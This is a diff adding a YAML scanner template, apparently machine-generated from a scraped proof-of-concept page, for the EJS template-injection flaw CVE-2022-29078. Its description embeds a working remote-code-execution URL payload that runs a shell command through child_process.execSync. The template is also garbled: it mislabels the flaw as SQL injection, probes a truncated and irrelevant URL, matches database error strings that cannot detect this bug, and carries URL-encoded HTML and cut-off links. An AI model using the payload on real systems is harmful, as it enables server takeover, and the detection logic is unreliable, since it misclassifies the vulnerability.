@@ -1,0 +1,143 @@
+Id:
+VulnIde: 'vuln-Tss-5473'
+Name: 'Github ejs 注入漏洞（CVE-2022-29078）'
+CVEId: 'CVE-2022-29078'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/page?id=2&settings[view'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/posts/ejs-server-side-template-injection-rce/'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Github ejs 注入漏洞（CVE-2022-29078）
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#UTE-2022-29078%3Cbr%3E
+  vuln ejs 3.1.6 docker%3C/p%3E
+  %3Ch1%3E# 设置%3C/h1%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Egit clone https://github.com/miko550/CVE-2022-29078.git 
+  cd CVE-2022-29078
+  docker build . -t miko/vuln-ejs
+  docker run -p 49160:8080 -d --name vuln-ejs miko/vuln-ejs
+  %3C/pre%3E
+  %3Cp%3E##用途%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ehttp://127.0.0.1:49160/
+  %3C/pre%3E
+  %3Cp%3E##利用%3C/p%3E
+  %3Ch1%3E在浏览器中%3C/h1%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ehttp://127.0.0.1:49160/page?id=2&settings[view options][outputFunctionName]=x;process.mainModule.require('child_process').execSync('touch /tmp/pwned');s
+  %3C/pre%3E
+  %3Cp%3E#验证利用%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Edocker exec -it vuln-ejs /bin/bash
+  ls -la /tmp
+  %3C/pre%3E
+  %3Cp%3E#参考%3Cbr%3E
+  %3Ca href="https://eslam.io/posts/ejs-server-side-template-injection-rce/"%3Ehttps://eslam.io/posts/ejs-server-side-template-injection-rce/%3C/a%3E%3Cbr%3E
+  %3Ca href="https://github.com/Olusamimaths/templating-with-ejs"%3Ehttps://github.com/Olusamimaths/templating-with-ejs%3C/a%3E%3C/p%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E
+  # CVE-2022-29078
+  vuln ejs 3.1.6 docker
+  ## Setup
+  ```
+  git clone https://github.com/miko550/C
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-9372）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109372
+  https://github.com/miko550/CVE-2022-29078
+  https://github.com/miko550/CVE-2022-29078.git
+  https://github.com/Olusamimaths/templating-with-ejs
+  https://github.com/Olusamimaths/templating-with-ejs%3C/a%3E%3C/p%3E
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Github ejs 注入漏洞（CVE-2022-29078）
+    Description: |
+      【语料描述】Github ejs 注入漏洞（CVE-2022-29078）
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#UTE-2022-29078%3Cbr%3E
+      vuln ejs 3.1.6 docker%3C/p%3E
+      %3Ch1%3E# 设置%3C/h1%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Egit clone https://github.com/miko550/CVE-2022-29078.git 
+      cd CVE-2022-29078
+      docker build . -t miko/vuln-ejs
+      docker run -p 49160:8080 -d --name vuln-ejs miko/vuln-ejs
+      %3C/pre%3E
+      %3Cp%3E##用途%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ehttp://127.0.0.1:49160/
+      %3C/pre%3E
+      %3Cp%3E##利用%3C/p%3E
+      %3Ch1%3E在浏览器中%3C/h1%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ehttp://127.0.0.1:49160/page?id=2&settings[view options][outputFunctionName]=x;process.mainModule.require('child_process').execSync('touch /tmp/pwned');s
+      %3C/pre%3E
+      %3Cp%3E#验证利用%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Edocker exec -it vuln-ejs /bin/bash
+      ls -la /tmp
+      %3C/pre%3E
+      %3Cp%3E#参考%3Cbr%3E
+      %3Ca href="https://eslam.io/posts/ejs-server-side-template-injection-rce/"%3Ehttps://eslam.io/posts/ejs-server-side-template-injection-rce/%3C/a%3E%3Cbr%3E
+      %3Ca href="https://github.com/Olusamimaths/templating-with-ejs"%3Ehttps://github.com/Olusamimaths/templating-with-ejs%3C/a%3E%3C/p%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      # CVE-2022-29078
+      vuln ejs 3.1.6 docker
+      ## Setup
+      ```
+      git clone https://github.com/miko550/C
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-9372）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-9372)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-9372). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
